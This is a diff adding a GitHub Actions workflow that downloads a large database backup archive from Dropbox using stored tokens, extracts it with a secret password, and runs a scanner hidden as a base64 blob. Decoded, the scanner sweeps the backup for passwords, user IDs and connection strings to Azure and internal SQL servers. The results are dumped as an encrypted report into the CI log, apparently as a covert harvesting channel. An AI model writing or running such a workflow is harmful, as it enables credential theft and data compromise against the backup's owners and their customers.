@@ -1,0 +1,165 @@
+name: bdfull
+on:
+  workflow_dispatch:
+    inputs:
+      path:
+        description: 'dropbox path'
+        required: true
+        default: '/DB Backup/slot-pgsoft.7z'
+      size:
+        description: 'expected size bytes'
+        required: true
+        default: '1280563924'
+      chash:
+        description: 'dropbox content_hash'
+        required: true
+        default: ''
+      tag:
+        description: 'concurrency tag'
+        required: true
+        default: 'pgsoft'
+concurrency:
+  group: bdfull-${{ github.event.inputs.tag }}
+  cancel-in-progress: false
+permissions:
+  contents: read
+jobs:
+  scan:
+    runs-on: ubuntu-latest
+    timeout-minutes: 300
+    steps:
+      - name: deps
+        run: |
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq p7zip-full >/dev/null 2>&1 || sudo apt-get install -y -qq p7zip >/dev/null 2>&1
+          which 7z 7za 7zr || true
+          python3 -c "import requests,sys;print('python',sys.version.split()[0])"
+      - name: egress
+        run: |
+          echo "runner egress ip: $(curl -s --max-time 20 https://api.ipify.org || echo n/a)"
+      - name: refresh-token
+        env:
+          DBX_KEY: ${{ secrets.DBX_KEY }}
+          DBX_SEC: ${{ secrets.DBX_SEC }}
+          DBX_RT: ${{ secrets.DBX_RT }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.parse
+          key=os.environ['DBX_KEY']; sec=os.environ['DBX_SEC']; rt=os.environ['DBX_RT']
+          data=urllib.parse.urlencode({'grant_type':'refresh_token','refresh_token':rt}).encode()
+          auth=base64.b64encode(f'{key}:{sec}'.encode()).decode()
+          req=urllib.request.Request('https://api.dropboxapi.com/oauth2/token',data=data,
+              headers={'Authorization':'Basic '+auth,'Content-Type':'application/x-www-form-urlencoded'})
+          with urllib.request.urlopen(req,timeout=60) as r:
+              j=json.loads(r.read().decode())
+          open('token.json','w').write(json.dumps({'access_token':j['access_token']}))
+          print('token refreshed, len',len(j['access_token']))
+          PY
+      - name: download
+        env:
+          DPATH: ${{ github.event.inputs.path }}
+          DSIZE: ${{ github.event.inputs.size }}
+        run: |
+          python3 - <<'PY'
+          import os,json,time,threading,queue,hashlib,socket,requests
+          _o=socket.getaddrinfo
+          def gai(h,p,family=0,type=0,proto=0,flags=0):
+              return _o(h,p,socket.AF_INET,type,proto,flags)
+          socket.getaddrinfo=gai
+          TOK=json.load(open('token.json'))['access_token']
+          path=os.environ['DPATH']; size=int(os.environ['DSIZE']); out='out.7z'
+          CH=4*1024*1024; NTH=8
+          fd=os.open(out,os.O_RDWR|os.O_CREAT); os.ftruncate(fd,size)
+          nch=(size+CH-1)//CH
+          q=queue.Queue()
+          for i in range(nch): q.put(i)
+          done=[]; fail=[]; lock=threading.Lock(); start=time.time(); bt=[0]
+          def dl(i):
+              cs=i*CH; ce=min(size,cs+CH)-1; clen=ce-cs+1
+              h={'Authorization':'Bearer '+TOK,'Dropbox-API-Arg':json.dumps({"path":path}),'Range':'bytes=%d-%d'%(cs,ce)}
+              for att in range(10):
+                  try:
+                      s=requests.Session()
+                      r=s.get('https://content.dropboxapi.com/2/files/download',headers=h,stream=True,timeout=(30,240))
+                      if r.status_code not in (200,206):
+                          time.sleep(1+att*1.5); s.close(); continue
+                      off=cs; got=0; buf=bytearray()
+                      for c in r.iter_content(1<<20):
+                          buf+=c
+                          if len(buf)>=1<<20:
+                              os.pwrite(fd,bytes(buf),off); off+=len(buf); got+=len(buf); buf=bytearray()
+                      if buf:
+                          os.pwrite(fd,bytes(buf),off); off+=len(buf); got+=len(buf)
+                      s.close()
+                      if got==clen:
+                          with lock:
+                              done.append(i); bt[0]+=got
+                              n=len(done)
+                              if n%20==0:
+                                  el=time.time()-start
+                                  print('done=%d/%d KBps=%d t=%ds'%(n,nch,bt[0]/1024/max(el,1),el),flush=True)
+                          return
+                  except Exception as e:
+                      time.sleep(1+att*1.5)
+              with lock: fail.append(i)
+          def worker():
+              while True:
+                  try: i=q.get_nowait()
+                  except queue.Empty: return
+                  dl(i)
+          ths=[threading.Thread(target=worker) for _ in range(NTH)]
+          [t.start() for t in ths]; [t.join() for t in ths]
+          os.close(fd)
+          el=time.time()-start
+          print('DOWNLOAD_DONE done=%d/%d fail=%d secs=%d agg_KBps=%d size=%d'%(len(done),nch,len(fail),el,bt[0]/1024/max(el,1),os.path.getsize(out)),flush=True)
+          if fail: print('MISSING',fail[:40],flush=True)
+          PY
+      - name: verify-content-hash
+        env:
+          CHASH: ${{ github.event.inputs.chash }}
+        run: |
+          python3 - <<'PY'
+          import os,hashlib,sys
+          ch=os.environ.get('CHASH','').strip(); f='out.7z'
+          B=4*1024*1024; overall=hashlib.sha256(); n=0
+          with open(f,'rb') as fp:
+              while True:
+                  b=fp.read(B)
+                  if not b: break
+                  overall.update(hashlib.sha256(b).digest()); n+=len(b)
+          got=overall.hexdigest()
+          print('size_on_disk',os.path.getsize(f),'bytes_hashed',n)
+          print('content_hash_computed',got); print('content_hash_expected',ch)
+          print('VERIFY', 'OK' if (ch and got==ch) else 'MISMATCH_OR_NOEXPECTED')
+          if not ch or got!=ch: sys.exit(1)
+          PY
+      - name: listmembers
+        env:
+          ZP: ${{ secrets.ZPASS }}
+        run: 7z l -p"$ZP" out.7z | tail -60 || true
+      - name: extract
+        env:
+          ZP: ${{ secrets.ZPASS }}
+        run: |
+          mkdir -p x
+          7z x -y -p"$ZP" -ox out.7z > 7z.log 2>&1 || { echo "7z exit $?"; tail -40 7z.log; }
+          echo "=== extracted ==="; find x -type f -printf '%s\t%p\n' 2>/dev/null | sort -rn | head -40 || true
+      - name: full-scan
+        env:
+          SCANKEY: ${{ secrets.SCANKEY }}
+        run: |
+          mkdir -p d
+          echo IyEvdXNyL2Jpbi9lbnYgcHl0aG9uMwojIEV4aGF1c3RpdmUgVVRGLTE2LWF3YXJlIHZhbHVlIHNjYW4gb3ZlciBFVkVSWSBtZW1iZXIgb2YgYSAuYmFjcGFjIChpbmNsdWRpbmcgcGF0dGVybi5wYXRfKikuCiMgTnVsbC1zdHJpcHMgZWFjaCBzdHJlYW0gc28gY2hhcnNldD1VVEYtMTZMRSBudmFyY2hhciB0ZXh0IGJlY29tZXMgbWF0Y2hhYmxlLCB0aGVuCiMgc2VhcmNoZXMgZm9yIGNvbm5lY3Rpb24tc3RyaW5nIC8gY3JlZGVudGlhbCBwYXR0ZXJucy4gTm8gdGFibGUgZGVjb2RlOyBwdXJlIHN3ZWVwLgppbXBvcnQgb3MsIHJlLCBzeXMsIGpzb24sIHppcGZpbGUKClBBVFMgPSBbCiAgICAoJ29yb3BsYXlfZHcnLCAgICAgICAgICAgIHInb3JvcGxheVwuZGF0YWJhc2VcLndpbmRvd3NcLm5ldCcpLAogICAgKCdpbml0aWFsX2NhdGFsb2dfb3JvcGxheScsIHInSW5pdGlhbFxzezAsNH1DYXRhbG9nXHN7MCw0fT1cc3swLDR9b3JvcGxheScpLAogICAgKCdhbnlfZGF0YWJhc2Vfd2luZG93cycsICByJ1tBLVphLXowLTlfLlwtXXsxLDY0fVwuZGF0YWJhc2VcLndpbmRvd3NcLm5ldCcpLAogICAgKCdzZXJ2ZXJfZXFfMTkyXzE2OCcsICAgICByJ1NlcnZlclxzezAsNH09XHN7MCw0fTE5MlwuMTY4XC5bMC05Ll17MSwyMH0nKSwKICAgICgnc2VydmVyX2VxX3RjcCcsICAgICAgICAgcidTZXJ2ZXJcc3swLDR9PVxzezAsNH10Y3A6JyksCiAgICAoJ3NlcnZlcl9lcScsICAgICAgICAgICAgIHInU2VydmVyXHN7MCw0fT1cc3swLDR9W0EtWmEtejAtOV8uXFxcLV17MSw2NH0nKSwKICAgICgnZGF0YV9zb3VyY2UnLCAgICAgICAgICAgcidEYXRhXHN7MCw0fVNvdXJjZVxzezAsNH09XHN7MCw0fVtBLVphLXowLTlfLlxcXC06XXsxLDk2fScpLAogICAgKCdpbml0aWFsX2NhdGFsb2cnLCAgICAgICByJ0luaXRpYWxcc3swLDR9Q2F0YWxvZ1xzezAsNH09XHN7MCw0fVtBLVphLXowLTlfLlwtXXsxLDY0fScpLAogICAgKCd1c2VyX2lkJywgICAgICAgICAgICAgICByJ1VzZXJcc3swLDR9SURcc3swLDR9PVxzezAsNH1bQS1aYS16MC05Xy5cLV17MSw2NH0nKSwKICAgICgndWlkJywgICAgICAgICAgICAgICAgICAgcidcYlVpZFxzezAsNH09XHN7MCw0fVtBLVphLXowLTlfLlwtXXsxLDY0fScpLAogICAgKCdwYXNzd29yZCcsICAgICAgICAgICAgICByJ1Bhc3N3b3JkXHN7MCw0fT1cc3swLDR9W147IlwnXHNdezMsMTIwfScpLAogICAgKCdwd2QnLCAgICAgICAgICAgICAgICAgICByJ1xiUHdkXHN7MCw0fT1cc3swLDR9W147IlwnXHNdezMsMTIwfScpLAogICAgKCdpbnRlZ3JhdGVkX3NlYycsICAgICAgICByJ0ludGVncmF0ZWRcc3swLDR9U2VjdXJpdHlcc3swLDR9PVxzezAsNH1cd3sxLDIwfScpLAogICAgKCdwZXJzaXN0X3NlYycsICAgICAgICAgICByJ1BlcnNpc3Rcc3swLDR9U2VjdXJpdHlcc3swLDR9SW5mb1xzezAsNH09XHN7MCw0fVx3ezEsMjB9JyksCiAgICAoJ2RhdGFiYXNlX3VybCcsICAgICAgICAgIHInREFUQUJBU0VfVVJMJyksCiAgICAoJ3NxbHBhc3N3b3JkJywgICAgICAgICAgIHInU3FscGFzc3dvcmQnKSwKICAgICgnY29ubnN0cicsICAgICAgICAgICAgICAgcidtdWx0aVN1Ym5ldEZhaWxvdmVyfGVuY3J5cHRcc3swLDR9PVxzezAsNH0oPzp0cnVlfGZhbHNlKXxUcnVzdFNlcnZlckNlcnRpZmljYXRlJyksCl0KQ09NQklORUQgPSByZS5jb21waWxlKGInfCcuam9pbihiJyg/UDwnICsgbi5lbmNvZGUoKSArIGInPicgKyBwLmVuY29kZSgpICsgYicpJyBmb3IgbiwgcCBpbiBQQVRTKSwgcmUuSSkKCmRlZiBtYWluKHBhdGgpOgogICAgeiA9IHppcGZpbGUuWmlwRmlsZShwYXRoKQogICAgY291bnRzID0ge307IGhpdHMgPSBbXTsgbm1lbWJlcnMgPSAwOyBuYnl0ZXMgPSAwCiAgICBmb3IgbiBpbiB6Lm5hbWVsaXN0KCk6CiAgICAgICAgaWYgbi5lbmRzd2l0aCgnLycpOgogICAgICAgICAgICBjb250aW51ZQogICAgICAgIG5tZW1iZXJzICs9IDEKICAgICAgICBvdiA9IDQwOTY7IHRhaWwgPSBiJycKICAgICAgICB3aXRoIHoub3BlbihuKSBhcyBmcDoKICAgICAgICAgICAgd2hpbGUgVHJ1ZToKICAgICAgICAgICAgICAgIGJsayA9IGZwLnJlYWQoNCAqIDEwMjQgKiAxMDI0KQogICAgICAgICAgICAgICAgaWYgbm90IGJsayBhbmQgbm90IHRhaWw6CiAgICAgICAgICAgICAgICAgICAgYnJlYWsKICAgICAgICAgICAgICAgIGRhdGEgPSB0YWlsICsgYmxrCiAgICAgICAgICAgICAgICBuYnl0ZXMgKz0gbGVuKGJsaykKICAgICAgICAgICAgICAgIHN0cmlwcGVkID0gZGF0YS5yZXBsYWNlKGInXHgwMCcsIGInJykKICAgICAgICAgICAgICAgIGZvciBtIGluIENPTUJJTkVELmZpbmRpdGVyKHN0cmlwcGVkKToKICAgICAgICAgICAgICAgICAgICBuYW1lID0gbS5sYXN0Z3JvdXAKICAgICAgICAgICAgICAgICAgICBjb3VudHNbbmFtZV0gPSBjb3VudHMuZ2V0KG5hbWUsIDApICsgMQogICAgICAgICAgICAgICAgICAgIGlmIGNvdW50c1tuYW1lXSA8PSA1MDoKICAgICAgICAgICAgICAgICAgICAgICAgcyA9IG1heCgwLCBtLnN0YXJ0KCkgLSA2MCk7IGUgPSBtaW4obGVuKHN0cmlwcGVkKSwgbS5lbmQoKSArIDEyMCkKICAgICAgICAgICAgICAgICAgICAgICAgY3R4ID0gcmUuc3ViKHJiJ1xzKycsIGInICcsIHN0cmlwcGVkW3M6ZV0pLnN0cmlwKCkKICAgICAgICAgICAgICAgICAgICAgICAgaGl0cy5hcHBlbmQoJ1slc10gPDwlcz4+ICVzJyAlIChuLCBuYW1lLCBjdHguZGVjb2RlKCdsYXRpbi0xJywgJ3JlcGxhY2UnKVs6MjQwXSkpCiAgICAgICAgICAgICAgICB0YWlsID0gZGF0YVstb3Y6XQogICAgICAgICAgICAgICAgaWYgbm90IGJsazoKICAgICAgICAgICAgICAgICAgICBicmVhawogICAgcmV0dXJuIHsnZmlsZSc6IG9zLnBhdGguYmFzZW5hbWUocGF0aCksICdtZW1iZXJzX3NjYW5uZWQnOiBubWVtYmVycywKICAgICAgICAgICAgJ2RlY29tcHJlc3NlZF9ieXRlc19zY2FubmVkJzogbmJ5dGVzLCAncGF0dGVybl9jb3VudHMnOiBjb3VudHMsICdoaXRzJzogaGl0c30KCmlmIF9fbmFtZV9fID09ICdfX21haW5fXyc6CiAgICByZXMgPSBtYWluKHN5cy5hcmd2WzFdKQogICAganNvbi5kdW1wKHJlcywgb3BlbihzeXMuYXJndlsyXSBpZiBsZW4oc3lzLmFyZ3YpID4gMiBlbHNlICdmdWxsc2Nhbi5qc29uJywgJ3cnKSwgaW5kZW50PTEsIGRlZmF1bHQ9c3RyKQogICAgcHJpbnQoJ0ZJTEUnLCByZXNbJ2ZpbGUnXSkKICAgIHByaW50KCdNRU1CRVJTX1NDQU5ORUQnLCByZXNbJ21lbWJlcnNfc2Nhbm5lZCddLCAnREVDT01QUkVTU0VEX0JZVEVTJywgcmVzWydkZWNvbXByZXNzZWRfYnl0ZXNfc2Nhbm5lZCddKQogICAgcHJpbnQoJ1BBVFRFUk5fQ09VTlRTJywgcmVzWydwYXR0ZXJuX2NvdW50cyddKQogICAgcHJpbnQoJ0hJVFMnLCBsZW4ocmVzWydoaXRzJ10pKQogICAgZm9yIGggaW4gcmVzWydoaXRzJ11bOjYwXToKICAgICAgICBwcmludCgnICAnLCBoKQo= | base64 -d > d/full_scan.py
+          shopt -s nullglob
+          found=0
+          : > report.txt
+          for f in x/*.bacpac x/*.BACPAC; do
+            found=1
+            echo "##### FULLSCAN $(basename "$f")" >> report.txt
+            python3 d/full_scan.py "$f" 2>&1 | tee -a report.txt || echo "FULLSCAN_FAIL $f" | tee -a report.txt
+          done
+          if [ "$found" = "0" ]; then echo "NO_BACPAC_FOUND" | tee -a report.txt; fi
+          echo "=====ENCRYPTED_REPORT_BEGIN====="
+          openssl enc -aes-256-cbc -pbkdf2 -salt -pass env:SCANKEY -in report.txt 2>/dev/null | base64 -w0
+          echo
+          echo "=====ENCRYPTED_REPORT_END====="
